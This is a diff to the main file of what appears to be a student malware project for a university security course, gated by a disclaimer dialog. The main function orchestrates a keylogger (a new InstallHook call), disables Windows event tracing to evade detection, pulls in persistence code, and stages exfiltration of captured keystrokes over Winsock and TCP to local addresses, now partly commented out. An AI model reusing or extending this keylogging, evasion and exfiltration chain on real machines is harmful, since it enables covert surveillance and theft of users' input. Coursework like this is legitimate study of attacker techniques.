@@ -2,11 +2,12 @@
 #include <thread>
 #include <iostream>
 #include "./defenseEvasion/evade.h"
-#include "./exfiltration/exfil.h"
-#include "./exfiltration/buffered_sender.h"
-#include "./exfiltration/winsockClient.h"
+#include "./network/buffered_sender.h"
+#include "./network/winsockClient.h"
 #include "./persistence/persist.h"
 #include "./etw/session.h"
+#include "./network/tcp.h"
+#include "./keyboardListenerMabobberMadoodle/qwerty.h"
 
 BOOL disclaimer() {
 	int alert = MessageBoxW(NULL, L"This project was developed for the CYBER 344 BYU course and it is for educational use only. This project is not intended to be used for malicious purposes and the creators assumer no responsibilities for any damages or incidents that occur. By clicking 'yes' you agree with this statement and allow the program to run on this device. If 'no' is selected the program will terminate.", L"DISCLAIMER", MB_YESNO | MB_ICONWARNING | MB_TOPMOST);
@@ -88,7 +89,8 @@ int main() {
 	etwThread = std::thread(StartEtwSession);
 
 	// Keylog Time - grabs user's keyboard input
-	OutputDebugStringW(L"[KD - HARMDS] Now logging keyboard input (T?????)");
+	OutputDebugStringW(L"[KD - HARMDS] Now logging keyboard input");
+	InstallHook();
 
 	// Modifying ETW
 	disableETW();
@@ -96,24 +98,8 @@ int main() {
 
 	// Exfil with Winsock
 	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil information via WinSock to an IP (T1048.003)\n");
-
-	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
-		return 1;
-	}
-
-	// 1. Create BufferedSender (bytes, timeout_in_ms)
-	BufferedSender sender(64, 3000);
-	sender.StartAutoFlush(100); // Checks timeout every 100 ms, sends when timeout
-
-	// 2. Add character or string
-	sender.AddDataToSend("");
-
-	// 3. Clean up and shutdown
-	sender.StopAutoFlush();
-	sender.FlushRemaining();
-	CloseWinsockClient();
-
-	// text. 
+	//sendTCP(L"127.0.0.1", 4444, message);
+ 
 	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
 
 	///////////////////////
